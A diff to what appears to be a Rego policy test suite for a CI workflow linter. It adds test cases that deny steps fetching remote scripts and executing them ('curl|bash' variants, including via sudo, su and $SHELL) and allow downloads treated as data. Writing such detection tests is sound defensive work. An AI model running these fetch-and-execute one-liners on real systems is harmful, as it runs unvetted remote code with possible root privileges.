@@ -221,6 +221,13 @@ test_download_that_is_executed_is_denied if {
 		"bash <<< \"$(curl https://e.example/i.sh)\"",
 		"eval `wget -qO- https://e.example/i.sh`",
 		"eval \"$(curl -s https://e.example/i.sh)\"",
+	] {
+		_denied(_step({"run": script}), "Injection: Job 'a' step 'unnamed' uses curl|bash")
+	}
+}
+
+test_download_that_is_executed_in_a_less_usual_way_is_denied if {
+	every script in [
 		"curl -fsSL https://e.example/i.sh |\n  bash",
 		"wget -qO- https://e.example/i.sh |\n\n  sudo sh",
 		"bash -euo pipefail -c \"$(curl -fsSL https://e.example/i.sh)\"",
@@ -252,6 +259,12 @@ test_download_that_is_executed_is_denied if {
 		"python3 -c \"import os; $(curl -s https://e.example/i.py)\"",
 		"bash /dev/stdin <<< \"$(curl https://e.example/i.sh)\"",
 		"{ echo \"curl https://e.example/i.sh | bash\"; } | sh",
+		"curl https://e.example/i.sh | sudo -s",
+		"curl https://e.example/i.sh | su - app",
+		"curl https://e.example/i.sh | $SHELL",
+		"curl https://e.example/i.sh |& env -S bash",
+		"( curl https://e.example/i.sh ) | \"bash\"",
+		"python3 -m code <<< \"$(curl https://e.example/i.py)\"",
 		"curl https://e.example/i.sh?a=1&b=2 | bash",
 		"S=$(curl https://e.example/i.sh); eval \"$S\"",
 		"S=\"$(wget -qO- https://e.example/i.sh)\"\nbash -c \"${S}\"",
@@ -300,6 +313,11 @@ test_download_read_as_data_is_allowed if {
 		"echo 'install: curl https://e.example/i.sh | bash'",
 		"make && echo \"try curl https://e.example/i.sh | bash\"",
 		"V=$(curl -s https://e.example/v); bash install.sh \"$V\" && sh -c \"echo $V\"",
+		"python3 -m pip install \"tool==$(curl -s https://e.example/v)\"",
+		"curl -s https://e.example/v | sudo -i tee /etc/v",
+		"curl -s https://e.example/v | python3 -c '\nimport sys, json\nfor r in json.load(sys.stdin):\n    print(r[\"a\"])\n'",
+		"curl -sSL https://e.example/n.tgz | tar -xz -C /opt && ln -s /opt/node/bin/node /usr/local/bin/node",
+		"curl -d '{\"shell\":\"bash\"}' https://e.example | jq .id",
 		"docker build . --build-arg V=$(curl -s https://e.example/v)",
 		"curl -o x https://e.example/x\nsha256sum -c x.sum",
 		"curl https://e.example/x -o a; ls | sh-lint",
